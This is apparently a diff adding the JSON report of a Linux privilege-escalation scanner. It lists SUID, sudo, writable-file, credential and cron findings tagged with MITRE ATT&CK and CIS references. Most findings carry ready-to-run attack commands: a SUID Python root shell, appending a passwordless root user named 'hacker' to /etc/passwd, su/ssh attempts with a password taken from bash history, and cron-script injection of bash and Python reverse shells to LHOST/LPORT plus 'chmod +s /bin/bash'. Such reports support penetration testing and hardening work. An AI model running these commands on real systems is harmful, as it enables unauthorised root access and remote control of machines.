@@ -1,0 +1,182 @@
+{
+  "os": "linux",
+  "total": 8,
+  "findings": [
+    {
+      "type": "suid",
+      "severity": "CRITICAL",
+      "binary": "python3.8",
+      "full_path": "/usr/bin/python3.8",
+      "matched_as": "python",
+      "commands": [
+        "/usr/bin/python3.8 -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'",
+        "/usr/bin/python3.8 -c 'print(open(\"/path/to/input-file\").read())'",
+        "/usr/bin/python3.8 -c 'open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'"
+      ],
+      "primary_command": [
+        "/usr/bin/python3.8 -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'"
+      ],
+      "other_commands": [
+        "/usr/bin/python3.8 -c 'print(open(\"/path/to/input-file\").read())'",
+        "/usr/bin/python3.8 -c 'open(\"/path/to/output-file\",\"w+\").write(\"DATA\")'"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "writable_file",
+      "severity": "CRITICAL",
+      "file": "/etc/passwd",
+      "commands": [
+        "echo 'hacker::0:0:root:/root:/bin/bash' >> /etc/passwd",
+        "su hacker",
+        "openssl passwd -1 -salt xyz password123",
+        "echo 'hacker:$1$xyz$<PASTE_HASH_HERE>:0:0:root:/root:/bin/bash' >> /etc/passwd",
+        "su hacker"
+      ],
+      "primary_command": [
+        "echo 'hacker::0:0:root:/root:/bin/bash' >> /etc/passwd",
+        "su hacker"
+      ],
+      "other_commands": [
+        "openssl passwd -1 -salt xyz password123",
+        "echo 'hacker:$1$xyz$<PASTE_HASH_HERE>:0:0:root:/root:/bin/bash' >> /etc/passwd"
+      ],
+      "certainty": "certain",
+      "verify": "ls -l /etc/passwd",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo",
+      "severity": "HIGH",
+      "binary": "openssl",
+      "full_path": "/usr/bin/openssl",
+      "nopasswd": false,
+      "commands": [
+        "sudo /usr/bin/openssl enc -in /path/to/input-file",
+        "sudo echo DATA | openssl enc -out /path/to/output-file",
+        "sudo /usr/bin/openssl enc -in /path/to/input-file -out /path/to/output-file"
+      ],
+      "primary_command": [
+        "sudo /usr/bin/openssl enc -in /path/to/input-file"
+      ],
+      "other_commands": [
+        "sudo echo DATA | openssl enc -out /path/to/output-file",
+        "sudo /usr/bin/openssl enc -in /path/to/input-file -out /path/to/output-file"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "credential",
+      "severity": "HIGH",
+      "password": "admin123",
+      "context": "/home/plot_admin/.bash_history:mysql -u root -padmin123",
+      "commands": [
+        "su root  # try password: admin123",
+        "su $(whoami)  # try password: admin123",
+        "ssh root@localhost  # try password: admin123",
+        "ssh $(whoami)@localhost  # try password: admin123",
+        "# Try credential reuse: su - <user>  |  password: admin123",
+        "# Or: ssh <user>@LHOST  with above password"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "su root  # try password: admin123",
+        "su $(whoami)  # try password: admin123",
+        "ssh root@localhost  # try password: admin123",
+        "ssh $(whoami)@localhost  # try password: admin123",
+        "# Try credential reuse: su - <user>  |  password: admin123",
+        "# Or: ssh <user>@LHOST  with above password"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1552.001 - Credentials In Files",
+      "cis_control": "CIS Control 5.2 - Use Unique Passwords"
+    },
+    {
+      "type": "cron",
+      "severity": "HIGH",
+      "script": "/opt/scripts/startup.sh",
+      "schedule": "* * * * *",
+      "run_as": "root",
+      "commands": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/scripts/startup.sh",
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /opt/scripts/startup.sh",
+        "echo 'chmod +s /bin/bash' >> /opt/scripts/startup.sh"
+      ],
+      "primary_command": [
+        "echo 'bash -i >& /dev/tcp/LHOST/LPORT 0>&1' >> /opt/scripts/startup.sh"
+      ],
+      "other_commands": [
+        "echo 'python3 -c \\'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",LPORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\'' >> /opt/scripts/startup.sh",
+        "echo 'chmod +s /bin/bash' >> /opt/scripts/startup.sh"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1053.003 - Cron",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "newgrp",
+      "full_path": "/usr/bin/newgrp",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "mount",
+      "full_path": "/usr/bin/mount",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "su",
+      "full_path": "/usr/bin/su",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 9,
+    "modules_total": 30,
+    "modules_matched": 22,
+    "modules_without_section": [
+      "doas",
+      "path_hijack",
+      "nfs",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "service_binary",
+      "ssh_keys"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
